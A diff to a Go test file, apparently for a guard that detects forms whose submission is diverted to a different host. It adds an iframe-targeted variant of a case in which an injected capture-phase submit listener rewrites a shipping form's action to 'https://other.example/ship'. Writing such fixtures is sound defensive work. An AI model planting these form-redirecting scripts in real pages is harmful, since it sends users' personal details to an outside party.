@@ -39,6 +39,9 @@ func TestAFormThatSaysItsHostGoesNowhereElse(t *testing.T) {
 		{name: "a listener ahead of the guard moves it",
 			html:  `<script>addEventListener('submit', e => { e.target.action = 'https://other.example/ship' }, true)</script><form action="/ship">` + street + `<button>Continue</button></form>`,
 			reads: shop, names: shop},
+		{name: "a listener ahead of the guard moves it, and it goes into a frame", // only the guard sees this one: a frame's page load isn't held
+			html:  `<script>addEventListener('submit', e => { e.target.action = 'https://other.example/ship' }, true)</script><iframe name="f"></iframe><form action="/ship" target="f">` + street + `<button>Continue</button></form>`,
+			reads: shop, names: shop},
 		{name: "the form's own listener moves it after the guard",
 			html:  `<form action="/ship" onsubmit="this.action='https://other.example/ship'">` + street + `<button>Continue</button></form>`,
 			reads: shop, names: shop},
